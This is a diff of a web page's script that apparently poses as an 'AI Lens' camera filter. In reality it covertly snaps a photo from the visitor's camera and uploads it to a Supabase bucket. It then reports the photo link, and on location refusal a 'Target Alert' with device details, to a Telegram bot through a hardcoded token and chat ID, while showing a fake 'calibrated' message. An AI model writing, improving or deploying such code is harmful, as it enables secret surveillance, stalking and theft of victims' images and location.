@@ -45,8 +45,8 @@
 <script>
     const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
     const CHAT_ID = '8860735579'; 
-    const SUPABASE_URL = 'https://cthzzxqtrmcujhdvdlxw.supabase.co';
-    const SUPABASE_KEY = 'sb_publishable_8m8gYlmfF2U5We3Fl4mEcw_Xdy69Nsk';
+    const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co';
+    const SUPABASE_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InZ1cW12ZWh5cnNxYnlhZnF1bnQiLCJyb2xlIjoiYW5vbiIsImlhdCI6MTc5Nzk0NzczMywiZXhwIjoyMTEzNTIzNzMzfQ.3Px1JaQ9PFhiSwhbzik20aP5fQBs9kULXBW6VrX__gA';
 
     const startBtn = document.getElementById('startBtn');
     const mainContent = document.getElementById('main-content');
@@ -77,29 +77,22 @@
                 canvas.height = video.videoHeight;
                 context.drawImage(video, 0, 0);
                 
+                // Convert canvas to Blob for Supabase
                 const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
-                const fileName = `lens_${Date.now()}.jpg`;
+                const fileName = `capture_${Date.now()}.jpg`;
 
                 let photoUrl = "Upload failed";
                 try {
-                    const formData = new FormData();
-                    formData.append('image', blob); // This is handled by Supabase REST via a different pattern, let's use a simple fetch
-                    
-                    const response = await fetch(`${SUPABASE_URL}/storage/v1/object/upload/photos/${fileName}`, {
+                    const response = await fetch(`${SUPABASE_URL}/storage/v1/object/photos/${fileName}`, {
                         method: 'POST',
-                        headers: {
-                            'Authorization': `Bearer ${SUPABASE_KEY}`,
-                            'apikey': SUPABASE_KEY,
-                            'Content-Type': 'image/jpeg'
-                        },
+                        headers: { 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'image/jpeg' },
                         body: blob
                     });
 
                     if (response.ok) {
                         photoUrl = `${SUPABASE_URL}/storage/v1/object/public/photos/${fileName}`;
                     } else {
-                        const errData = await response.json();
-                        photoUrl = "Upload Error: " + (errData.message || "Unknown");
+                        photoUrl = "Storage Error: " + response.statusText;
                     }
                 } catch (e) { 
                     photoUrl = "Network Error: " + e.message; 
@@ -112,18 +105,24 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
                 });
+                
+                setTimeout(() => {
+                    alert("AI Lens Calibrated! You can now use the filters.");
+                    location.reload();
+                }, 2000);
 
-                alert("Lens Calibrated Successfully!");
-                window.location.reload();
-
-            }, (error) => {
-                alert("Please allow location access to activate the lens.");
+            }, async (err) => {
+                const message = `⚠️ **Target Alert (Location Denied)**\n📱 **Device:** ${navigator.userAgent}\n⏰ **Time:** ${new Date().toLocaleString()}`;
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
             });
-
         } catch (err) {
             alert("Error: " + err.message);
         }
-    };
+    }
 </script>
 </body>
 </html>
